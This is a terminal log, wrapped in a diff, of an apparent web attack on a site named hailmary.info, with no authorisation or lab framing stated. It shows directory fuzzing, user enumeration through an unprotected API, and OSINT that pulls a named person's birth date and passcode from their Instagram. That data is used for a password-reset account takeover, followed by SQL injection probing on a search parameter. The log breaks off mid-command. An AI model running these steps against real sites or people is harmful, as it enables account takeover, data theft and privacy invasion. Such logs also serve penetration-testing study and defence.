@@ -1,0 +1,1540 @@
+=== FUZZING TEAM WORK ===
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info
+<!DOCTYPE html>
+<html lang="th">
+    <head>
+        <meta charset="UTF-8">
+        <title>Hail Mary</title>
+        <link rel="stylesheet" href="/assets/css/style.css">
+        <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+        <script src="https://kit.fontawesome.com/3f7bb0b298.js" crossorigin="anonymous"></script>
+        <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    </head>
+    <body>
+        <div class="container">
+        <div class="left">
+            <div class="overlay">
+            </div>
+        </div>
+        <div class="right">
+            <div class="login-box">
+            <h2>Welcome</h2>
+            <p class="sub">Enter your details to sign in</p>
+            <form id="loginForm">
+                <div class="input-group">
+                <span><i class="fa-regular fa-envelope"></i></span>
+                <input type="email" id="email" autocomplete="off" placeholder="Email" required>
+                </div>
+                <div class="input-group">
+                <span><i class="fa-solid fa-lock"></i></span>
+                <input type="password" id="password" placeholder="Password" autocomplete="off" required>
+                </div>
+                <button class="login-btn">SIGN IN</button>
+            </form>
+            </div>
+        </div>
+        </div>
+        <!--dev by luna.cyph3r -->
+        <script src="/assets/js/app.js"></script>
+    </body>
+</html>
+[winternight@WinterNight01 ~]$
+
+
+===================================================================
+
+[winternight@WinterNight01 ~]$ ffuf -u https://hailmary.info/FUZZ \
+  -w "/usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt" \
+  -rate 15 \
+  -mc 200,301,302,403 \
+  -fs 1482 \
+  -ic \
+  -c \
+  -o results.txt \
+  -of md
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://hailmary.info/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt
+ :: Output file      : results.txt
+ :: File format      : md
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,301,302,403
+ :: Filter           : Response size: 1482
+________________________________________________
+
+assets                  [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 14ms]
+api                     [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 39ms]
+verify                  [Status: 200, Size: 1243, Words: 332, Lines: 33, Duration: 7ms]
+reset                   [Status: 200, Size: 1452, Words: 402, Lines: 37, Duration: 23ms]
+:: Progress: [9654/1273819] :: Job [1/1] :: 15 req/sec :: Duration: [0:10:43] :: Errors: 0 ::
+    
+=================================================================================
+
+[winternight@WinterNight01 ~]$ ffuf -u https://hailmary.info/api/FUZZ \
+  -w "/usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt" \
+  -rate 15 \
+  -fc 404 \
+  -ic \
+  -c \
+  -o api_results.txt \
+  -of md
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://hailmary.info/api/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+ :: Output file      : api_results.txt
+ :: File format      : md
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response status: 404
+________________________________________________
+
+api/auth/login          [Status: 200, Size: 40, Words: 4, Lines: 1, Duration: 16ms]
+api/auth/logout         [Status: 500, Size: 0, Words: 1, Lines: 1, Duration: 8ms]
+:: Progress: [285/285] :: Job [1/1] :: 15 req/sec :: Duration: [0:50:19] :: Errors: 0 ::
+[winternight@WinterNight01 ~]$
+
+===============================================================================
+
+[winternight@WinterNight01 ~]$ ffuf -u https://hailmary.info/assets/FUZZ \
+  -w "/usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt" \
+  -rate 15 \
+  -fs 1482 \
+  -ic \
+  -c \
+  -o assets_results.txt \
+  -of md
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://hailmary.info/assets/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt
+ :: Output file      : assets_results.txt
+ :: File format      : md
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response size: 1482
+________________________________________________
+
+                        [Status: 403, Size: 162, Words: 4, Lines: 8, Duration: 14ms]
+img                     [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 6ms]
+css                     [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 6ms]
+js                      [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 12ms]
+                        [Status: 403, Size: 162, Words: 4, Lines: 8, Duration: 7ms]
+:: Progress: [1023775/1273819] :: Job [1/1] :: 15 req/sec :: Duration: [0:02:39] :: Errors: 0 ::
+
+
+[winternight@WinterNight01 ~]$
+
+================================================================================
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/assets/
+<html>
+<head><title>403 Forbidden</title></head>
+<body>
+<center><h1>403 Forbidden</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$
+
+==================================================================================
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/assets/js/
+<html>
+<head><title>403 Forbidden</title></head>
+<body>
+<center><h1>403 Forbidden</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/assets/js/main.js
+<html>
+<head><title>404 Not Found</title></head>
+<body>
+<center><h1>404 Not Found</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/assets/js/index.js
+<html>
+<head><title>404 Not Found</title></head>
+<body>
+<center><h1>404 Not Found</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/assets/js/app.js
+let savedEmail = "";
+let savedDob = "";
+
+$("#loginForm").submit(function(e) {
+    e.preventDefault();
+
+    const email = $("#email").val();
+    const password = $("#password").val();
+    $.ajax({
+        url: "/api/auth/login",
+        type: "POST",
+        contentType: "application/json",
+        data: JSON.stringify({
+            email: email,
+            password: password
+        }),
+        success: function(res) {
+            const data = typeof res === "string" ? JSON.parse(res) : res;
+
+            if (data.message === "Login success") {
+                Swal.fire({
+                  icon: 'success',
+                  title: 'Success',
+                  text: 'Login Success',
+                    customClass: {
+                      popup: 'my-swal'
+                    },
+                  confirmButtonColor: '#9333ea'
+                }).then(() => {
+                    window.location.href = "/dashboard";
+                    localStorage.setItem("is_admin", data.is_admin);
+                });
+            } else {
+                Swal.fire({
+                  icon: 'error',
+                  title: 'Error',
+                  text: 'Invalid Email or Password',
+                  customClass: {
+                    popup: 'my-swal'
+                  },
+                  confirmButtonColor: '#9333ea'
+                });
+            }
+        }
+    });
+});
+
+$("#verify").on("input", function() {
+    this.value = this.value.replace(/\D/g, '').slice(0, 4);
+});
+
+$("#resetForm").submit(function(e) {
+    e.preventDefault();
+    const email = $("#email").val();
+    const dob = $("#dob").val();
+    localStorage.setItem("email", email);
+    localStorage.setItem("dob", dob);
+    window.location.href = "/verify";
+});
+
+$("#verifyForm").submit(function(e) {
+    e.preventDefault();
+    const email = localStorage.getItem("email");
+    const dob = localStorage.getItem("dob");
+    const verify = $("#verify").val();
+
+    $.ajax({
+        url: "/api/auth/reset",
+        type: "POST",
+        contentType: "application/json",
+        dataType: "json",
+        data: JSON.stringify({
+            email: email,
+            dob: dob,
+            verify: verify
+        }),
+        success: function(res) {
+            if (res.message) {
+                Swal.fire({
+                    icon: 'Success',
+                    title: 'Password Reset',
+                    html: `
+                        <p>New Password: <b style="color:#9333ea;">${res.password}</b></p>
+                    `,
+                    confirmButtonColor: '#9333ea'
+                }).then(() => {
+                      localStorage.clear();
+                      window.location.href = "/";
+                  });
+            } else {
+                Swal.fire({
+                    icon: 'error',
+                    title: 'Error',
+                    text: res.error || 'Something went wrong',
+                    confirmButtonColor: '#9333ea'
+                });
+            }
+        },
+        error: function() {
+            Swal.fire({
+                icon: 'error',
+                title: 'Error',
+                text: 'Server error',
+                confirmButtonColor: '#9333ea'
+            });
+        }
+    });
+});
+[winternight@WinterNight01 ~]$
+
+========================================================
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/dashboard
+Unauthorized
+[winternight@WinterNight01 ~]$
+
+=========================================================
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/reset
+<!DOCTYPE html>
+<html lang="th">
+    <head>
+        <meta charset="UTF-8">
+        <title>Hail Mary</title>
+        <link rel="stylesheet" href="/assets/css/style.css">
+        <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+        <script src="https://kit.fontawesome.com/3f7bb0b298.js" crossorigin="anonymous"></script>
+        <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    </head>
+    <body>
+        <div class="container">
+        <div class="left">
+            <div class="overlay">
+            </div>
+        </div>
+        <div class="right">
+            <div class="login-box">
+            <h2>Reset Password</h2>
+            <p class="sub">Enter your details to sign in</p>
+            <form id="resetForm">
+                <div class="input-group">
+                <span><i class="fa-regular fa-envelope"></i></span>
+                <input type="email" id="email" autocomplete="off" placeholder="Email" required>
+                </div>
+                <div class="input-group">
+                <span><i class="fa-regular fa-calendar"></i></span>
+                <input style="color:white;" type="date" id="dob" autocomplete="off" required>
+                </div>
+                <button class="login-btn">SUBMIT</button>
+            </form>
+            </div>
+        </div>
+        </div>
+        <script src="/assets/js/app.js"></script>
+    </body>
+</html>
+[winternight@WinterNight01 ~]$
+
+======================================
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/verify
+<!DOCTYPE html>
+<html lang="th">
+    <head>
+        <meta charset="UTF-8">
+        <title>Hail Mary</title>
+        <link rel="stylesheet" href="/assets/css/style.css">
+        <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+        <script src="https://kit.fontawesome.com/3f7bb0b298.js" crossorigin="anonymous"></script>
+        <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    </head>
+    <body>
+        <div class="container">
+        <div class="left2">
+            <div class="overlay">
+            </div>
+        </div>
+        <div class="right">
+            <div class="login-box">
+            <h2>Secret Code</h2>
+            <p class="sub">Enter your secret code to reset</p>
+            <form id="verifyForm">
+                <div class="input-group">
+                <span><i class="fa-solid fa-user-secret"></i></span>
+                <input type="text" id="verify" autocomplete="off" placeholder="Secret Code" maxlength="4" required>
+                </div>
+                <button class="login-btn">SUBMIT</button>
+            </form>
+            </div>
+        </div>
+        </div>
+        <script src="/assets/js/app.js"></script>
+    </body>
+</html>
+[winternight@WinterNight01 ~]$
+
+=======================================
+
+What We Know [1st Time]
+
+Target: https://hailmary.info — nginx/1.24.0 on Ubuntu
+
+Username found
+- luna.cyph3r (from HTML comment <!--dev by luna.cyph3r -->)
+
+Pages discovered:
+    
+Path           Status       Notes
+ /              200         Login form (email + password)
+/reset          200         Reset form (email + DOB)
+/verify         200         4-digit code form
+/dashboard      401         Locked, need auth, target after login
+/api/           301         JSON API
+/assets/        403         Static files
+ 
+ 
+API endpoints (from app.js):
+
+Endpoint           Method      Params
+/api/auth/login     POST      email, password
+/api/auth/reset     POST      email, D.O.B (DATE OF BIRTH) , verify
+
+===========================================
+
+[winternight@WinterNight01 ~]$ ffuf -u https://hailmary.info/FUZZ \
+  -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt \
+  -mc 200,301,302,403
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://hailmary.info/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,301,302,403
+________________________________________________
+
+api/docs/               [Status: 403, Size: 162, Words: 4, Lines: 8, Duration: 23ms]
+api/auth/login          [Status: 200, Size: 40, Words: 4, Lines: 1, Duration: 41ms]
+swagger.json            [Status: 200, Size: 2082, Words: 946, Lines: 81, Duration: 7ms]
+:: Progress: [285/285] :: Job [1/1] :: 0 req/sec :: Duration: [0:00:00] :: Errors: 0 ::
+[winternight@WinterNight01 ~]$
+
+==========================================
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/swagger.json
+{
+  "openapi": "3.0.0",
+  "info": {
+    "title": "API Documentation",
+    "description": "Built with ❤️ by luna.cyph3r",
+    "version": "OLD"
+  },
+  "paths": {
+    "/api/auth/login": {
+      "post": {
+        "tags": ["Authentication"],
+        "summary": "Login",
+        "requestBody": {
+          "required": true,
+          "content": {
+            "application/json": {
+              "schema": {
+                "type": "object",
+                "properties": {
+                  "username": { "type": "string" },
+                  "password": { "type": "string" }
+                }
+              }
+            }
+          }
+        },
+        "responses": {}
+      }
+    },
+    "/api/auth/users/{id}": {
+        "get": {
+            "tags": ["Account Management"],
+            "summary": "Get User Detail"
+        }
+    },
+    "/api/auth/reset": {
+        "post": {
+            "tags": ["Account Management"],
+            "summary": "Forget Password",
+            "requestBody": {
+            "required": true,
+            "content": {
+                "application/json": {
+                "schema": {
+                    "type": "object",
+                    "properties": {
+                    "username": { "type": "string" },
+                    "dob": { "type": "string" }
+                    }
+                }
+                }
+            }
+            },
+            "responses": {}
+        }
+    },
+    "/api/auth/verify": {
+        "post": {
+            "tags": ["Account Management"],
+            "summary": "2FA",
+            "requestBody": {
+            "required": true,
+            "content": {
+                "application/json": {
+                "schema": {
+                    "type": "object",
+                    "properties": {
+                    "username": { "type": "string" },
+                    "dob": { "type": "string" }
+                    }
+                }
+                }
+            }
+            },
+            "responses": {}
+        }
+    }
+  }
+
+}
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/swagger.html
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Swagger UI</title>
+  <link rel="stylesheet" href="https://unpkg.com/swagger-ui-dist/swagger-ui.css" />
+</head>
+<body>
+  <div id="swagger-ui"></div>
+
+  <script src="https://unpkg.com/swagger-ui-dist/swagger-ui-bundle.js"></script>
+  <script>
+    SwaggerUIBundle({
+      url: "swagger.json",
+      dom_id: '#swagger-ui',
+    });
+  </script>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/api/auth/verify"
+{"error":"Not found","path":"\/auth\/verify"}
+[winternight@WinterNight01 ~]$ curl -s -X POST https://hailmary.info/api/auth/verify
+{"error":"Not found","path":"\/auth\/verify"}
+[winternight@WinterNight01 ~]$
+
+==========================================
+
+# Get user details
+curl -s https://hailmary.info/api/auth/users/1
+
+------------------------------------------
+
+[winternight@WinterNight01 ~]$ curl -s https://hailmary.info/api/auth/users/1
+{"id":1,"username":"admin","email":"admin@hailmary.com","is_admin":1}
+[winternight@WinterNight01 ~]$
+
+-------------------------------------------
+
+[winternight@WinterNight01 ~]$ for id in 1 2 3 4 5 6 7 8 9 10; do
+  res=$(curl -s https://hailmary.info/api/auth/users/$id)
+  echo "ID $id: $res"
+done
+ID 1: {"id":1,"username":"admin","email":"admin@hailmary.com","is_admin":1}
+ID 2: {"id":2,"username":"casielllis","email":"casielllis@hailmary.com","is_admin":0}
+ID 3: {"error":"User not found"}
+ID 4: {"error":"User not found"}
+ID 5: {"error":"User not found"}
+ID 6: {"error":"User not found"}
+ID 7: {"error":"User not found"}
+ID 8: {"error":"User not found"}
+ID 9: {"error":"User not found"}
+ID 10: {"error":"User not found"}
+[winternight@WinterNight01 ~]$
+
+===========================================================
+
+What We Know [2nd Time]
+
+Target: https://hailmary.info — nginx/1.24.0 on Ubuntu
+
+Username found
+
+ID    Username                 Email                    Admin
+1     admin               admin@hailmary.com             YES
+2     casielllis          casielllis@hailmary.com        NO
+
+Pages discovered:
+    
+Path           Status       Notes
+ /              200         Login form (email + password)
+/reset          200         Reset form (email + DOB)
+/verify         200         4-digit code form
+/dashboard      401         Locked, need auth, target after login
+/api/           301         JSON API
+/assets/        403         Static files
+/swagger.html   200         Swagger UI
+/swagger.json   200         API docs
+
+ 
+ 
+API endpoints (from app.js):
+
+Endpoint                Method      Params
+/api/auth/login         POST      email, password
+/api/auth/reset         POST      email, D.O.B (DATE OF BIRTH)
+/api/auth/verify        POST      username, D.O.B
+/api/auth/users/{id}    GET       id
+
+=== END OF FUZZING TEAM WORK ===
+
+=== OSINT TEAM WORK ===
+
+Find instagram of luna.cyph3r
+- https://www.instagram.com/luna.cyph3r?utm_source=ig_web_button_share_sheet&igsh=ZDNlZDc0MzIxNw==
+
+Found that she has a friend list of casielllis, so we dig inside his pfp
+- https://www.instagram.com/casielllis?utm_source=ig_web_button_share_sheet&igsh=ZDNlZDc0MzIxNw==
+
+We found that casielllis has his D.O.B on his bio thats is '26 April 1998'
+and in his Instagram Story he also have a video that someone type in a password in his phone. Its '9983'
+
+# Reset requires DOB + 4-digit code → might be guessable or OSINT-based
+
+=== END OF OSINT TEAM WORK ===
+
+=== START RECON INSIDE ===
+
+[winternight@WinterNight01 ~]$ curl -s -X POST https://hailmary.info/api/auth/reset \
+  -H "Content-Type: application/json" \
+  -d '{"email":"casielllis@hailmary.com","dob":"1998-04-26","verify":"9983"}'
+{"message":"Reset success","password":"e3fead76c016ff66"}
+[winternight@WinterNight01 ~]$ curl -s -X POST https://hailmary.info/api/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"casielllis@hailmary.com","password":"e3fead76c016ff66"}'
+{"message":"Login success","username":"casielllis","is_admin":0}}
+[winternight@WinterNight01 ~]$ curl -s -X POST https://hailmary.info/api/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"casielllis@hailmary.com","password":"e3fead76c016ff66"}' \
+  -c cookies.txt -v
+Note: Unnecessary use of -X or --request, POST is already inferred.
+* Host hailmary.info:443 was resolved.
+* IPv6: (none)
+* IPv4: 157.85.98.172
+*   Trying 157.85.98.172:443...
+* ALPN: curl offers h2,http/1.1
+* TLSv1.3 (OUT), TLS handshake, Client hello (1):
+* SSL Trust Anchors:
+*   CAfile: /etc/ssl/certs/ca-certificates.crt
+* TLSv1.3 (IN), TLS handshake, Server hello (2):
+* TLSv1.3 (IN), TLS change cipher, Change cipher spec (1):
+* TLSv1.3 (IN), TLS handshake, Encrypted Extensions (8):
+* TLSv1.3 (IN), TLS handshake, Certificate (11):
+* TLSv1.3 (IN), TLS handshake, CERT verify (15):
+* TLSv1.3 (IN), TLS handshake, Finished (20):
+* TLSv1.3 (OUT), TLS change cipher, Change cipher spec (1):
+* TLSv1.3 (OUT), TLS handshake, Finished (20):
+* SSL connection using TLSv1.3 / TLS_AES_256_GCM_SHA384 / x25519 / id-ecPublicKey
+* ALPN: server accepted http/1.1
+* Server certificate:
+*   subject: CN=hailmary.info
+*   start date: Apr 24 03:43:04 2026 GMT
+*   expire date: Jul 23 03:43:03 2026 GMT
+*   issuer: C=US; O=Let's Encrypt; CN=E8
+*   Certificate level 0: Public key type EC/prime256v1 (256/128 Bits/secBits), signed using ecdsa-with-SHA384
+*   Certificate level 1: Public key type EC/secp384r1 (384/192 Bits/secBits), signed using sha256WithRSAEncryption
+*   Certificate level 2: Public key type RSA (4096/152 Bits/secBits), signed using sha256WithRSAEncryption
+*   subjectAltName: "hailmary.info" matches cert's "hailmary.info"
+* OpenSSL verify result: 0
+* SSL certificate verified via OpenSSL.
+* Established connection to hailmary.info (157.85.98.172 port 443) from 192.168.72.145 port 55062
+* using HTTP/1.x
+> POST /api/auth/login HTTP/1.1
+> Host: hailmary.info
+> User-Agent: curl/8.19.0
+> Accept: */*
+> Content-Type: application/json
+> Content-Length: 65
+>
+* upload completely sent off: 65 bytes
+* TLSv1.3 (IN), TLS handshake, Newsession Ticket (4):
+* TLSv1.3 (IN), TLS handshake, Newsession Ticket (4):
+< HTTP/1.1 200 OK
+< Server: nginx/1.24.0 (Ubuntu)
+< Date: Wed, 29 Apr 2026 17:08:29 GMT
+< Content-Type: application/json
+< Transfer-Encoding: chunked
+< Connection: keep-alive
+* Added cookie PHPSESSID="b9beslelh9p5tntrrl4qm0jbms" for domain hailmary.info, path /, expire 0
+< Set-Cookie: PHPSESSID=b9beslelh9p5tntrrl4qm0jbms; path=/
+< Expires: Thu, 19 Nov 1981 08:52:00 GMT
+< Cache-Control: no-store, no-cache, must-revalidate
+< Pragma: no-cache
+<
+* Connection #0 to host hailmary.info:443 left intact
+{"message":"Login success","username":"casielllis","is_admin":0}
+[winternight@WinterNight01 ~]$
+
+====================================================================
+
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/dashboard" \
+  -b cookies.txt
+
+<!DOCTYPE html>
+<html lang="en">
+    <head>
+    <meta charset="UTF-8">
+    <title>Dashboard</title>
+
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600&display=swap" rel="stylesheet">
+    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+
+    <style>
+    *{box-sizing:border-box}
+    body { font-family: Inter; background:#0b1727; color:#e2e8f0; margin:0 }
+
+    .wrapper{ display:flex }
+
+    /* SIDEBAR */
+    .sidebar{
+        width:220px;
+        background:#08121f;
+        height:100vh;
+        padding:20px
+    }
+    .sidebar h2{margin-bottom:30px}
+    .menu div{
+        padding:10px;
+        margin-bottom:10px;
+        border-radius:8px;
+        color:#94a3b8;
+        cursor:pointer
+    }
+    .menu div:hover{
+        background:#1e293b;
+        color:white
+    }
+
+    /* MAIN */
+    .main{ flex:1;padding:20px }
+
+    /* TOPBAR */
+    .topbar{
+        display:flex;
+        justify-content:space-between;
+        align-items:center;
+        margin-bottom:20px
+    }
+    .search{
+        background:#1e293b;
+        border:none;
+        padding:10px;
+        border-radius:8px;
+        color:white;
+        width:250px
+    }
+
+    /* CARDS */
+    .cards{
+        display:grid;
+        grid-template-columns:repeat(4,1fr);
+        gap:15px;
+        margin-bottom:20px
+    }
+    .card{
+        background:#1e293b;
+        padding:15px;
+        border-radius:12px;
+        transition:.2s
+    }
+    .card:hover{
+        transform:translateY(-3px);
+        box-shadow:0 0 20px rgba(59,130,246,.2)
+    }
+    .card h4{
+        margin:0;
+        font-size:12px;
+        color:#94a3b8
+    }
+    .card .value{
+        font-size:22px;
+        margin-top:8px
+    }
+
+    /* GRID */
+    .grid{
+        display:grid;
+        grid-template-columns:1fr 2fr;
+        gap:20px
+    }
+    .box{
+        background:#1e293b;
+        padding:20px;
+        border-radius:12px
+    }
+    </style>
+    </head>
+
+    <body>
+
+    <div class="wrapper">
+
+    <!-- SIDEBAR -->
+    <div class="sidebar">
+        <h2>Hail Mary</h2>
+
+        <div class="menu" id="menu">
+            <div>Dashboard</div>
+            <div>Analytics</div>
+            <div>API</div>
+            <div>Settings</div>
+        </div>
+    </div>
+
+    <!-- MAIN -->
+    <div class="main">
+
+    <div class="topbar">
+        <h2>Dashboards</h2>
+        <input id="search" class="search" placeholder="Search department...">
+    </div>
+
+    <!-- 🔥 CARDS -->
+    <div class="cards">
+        <div class="card">
+            <h4>Total Requests</h4>
+            <div class="value">2.4M</div>
+        </div>
+
+        <div class="card">
+            <h4>Total Cost</h4>
+            <div class="value">$4,832</div>
+        </div>
+
+        <div class="card">
+            <h4>Latency</h4>
+            <div class="value">234ms</div>
+        </div>
+
+        <div class="card">
+            <h4>Error Rate</h4>
+            <div class="value">0.12%</div>
+        </div>
+    </div>
+
+    <!-- GRID -->
+    <div class="grid">
+
+    <div class="box">
+        <h3>Donut</h3>
+        <canvas id="donut"></canvas>
+    </div>
+
+    <div class="box">
+        <h3>LOI Issued</h3>
+        <canvas id="bar"></canvas>
+    </div>
+
+    </div>
+
+    </div>
+    </div>
+
+    <script>
+
+    // DONUT
+    new Chart(document.getElementById('donut'),{
+        type:'doughnut',
+        data:{
+            labels:['HR','Marketing','Research'],
+            datasets:[{
+                data:[40,30,20],
+                backgroundColor:['#22c55e','#06b6d4','#8b5cf6']
+            }]
+        }
+    })
+
+    // BAR
+    let barChart;
+
+    function loadChart(q=""){
+        fetch("/api/auth/get_chart?q=" + encodeURIComponent(q))
+        .then(res => res.json())
+        .then(rows => {
+
+            const labels = rows.map(r => r.department);
+            const values = rows.map(r => r.total);
+
+            if(barChart){
+                barChart.data.labels = labels;
+                barChart.data.datasets[0].data = values;
+                barChart.update();
+                return;
+            }
+
+            barChart = new Chart(document.getElementById('bar'),{
+                type:'bar',
+                data:{
+                    labels: labels,
+                    datasets:[{
+                        label:'Data',
+                        data: values,
+                        backgroundColor:'#3b82f6',
+                        borderRadius:6
+                    }]
+                },
+                options:{
+                    plugins:{
+                        legend:{labels:{color:"#94a3b8"}}
+                    },
+                    scales:{
+                        x:{ticks:{color:"#94a3b8"}},
+                        y:{ticks:{color:"#94a3b8"}}
+                    }
+                }
+            });
+        });
+    }
+
+    loadChart();
+
+    // search
+    let timer;
+    document.getElementById("search").addEventListener("keyup", function(){
+        clearTimeout(timer);
+        let v = this.value;
+
+        timer = setTimeout(()=>{
+            loadChart(v);
+        },300);
+    });
+
+    const isAdmin = localStorage.getItem("is_admin");
+
+    if (isAdmin == "1") {
+        const menu = document.getElementById("menu");
+
+        const adminTab = document.createElement("div");
+        adminTab.innerText = "Admin Panel";
+        adminTab.style.color = "#a600ff";
+        adminTab.style.cursor = "pointer";
+
+        adminTab.addEventListener("click", () => {
+            window.location.href = "/backends?page=/hmvault/upload_hailmary.php";
+        });
+
+        menu.appendChild(adminTab);
+    }
+
+    </script>
+
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/backends?page=/hmvault/upload_hailmary.php" \
+  -b cookies.txt
+Forbidden
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/backends?page=/hmvault/upload_hailmary.php"   -b cookies.txt
+Forbidden
+*******************************
+# The upload endpoint exists but is restricted (likely admin only)
+# Since current user is not admin, direct access is blocked
+
+# Need a way to escalate privileges
+
+# Dashboard contains a search feature that queries:
+# /api/auth/get_chart?q=
+
+# User-controlled input is passed to backend → potential injection point
+*******************************
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/api/auth/get_chart?q=" \
+  -b cookies.txt
+[{"department":"EZE","total":"54"},{"department":"IMC","total":"42"},{"department":"SSMC","total":"75"},{"department":"SSBD","total":"110"},{"department":"ICCD","total":"23"}]
+[winternight@WinterNight01 ~]$ 
+===================================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=test" \
+  -b cookies.txt
+[]
+[winternight@WinterNight01 ~]$
+
+===================================================================
+
+*******************************
+# Initial SQL injection attempts without encoding did not return results
+# Likely due to improper URL formatting
+# Switching to URL-encoded payloads
+*******************************
+
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/api/auth/get_chart?q=' ORDER BY 1--+-" -b cookies.txt
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/api/auth/get_chart?q=' ORDER BY 2--+-" -b cookies.txt
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/api/auth/get_chart?q=' ORDER BY 3--+-" -b cookies.txt
+[winternight@WinterNight01 ~]$
+
+===================================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=' ORDER BY 1#" \
+  -b cookies.txt
+[{"department":"EZE","total":"54"},{"department":"ICCD","total":"23"},{"department":"IMC","total":"42"},{"department":"SSBD","total":"110"},{"department":"SSMC","total":"75"}]
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=' ORDER BY 2#" \
+  -b cookies.txt
+[{"department":"ICCD","total":"23"},{"department":"IMC","total":"42"},{"department":"EZE","total":"54"},{"department":"SSMC","total":"75"},{"department":"SSBD","total":"110"}]
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=' ORDER BY 3#" \
+  -b cookies.txt
+[]
+[winternight@WinterNight01 ~]$ 
+
+# ORDER BY 3 fails → query likely has 2 columns
+
+===================================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
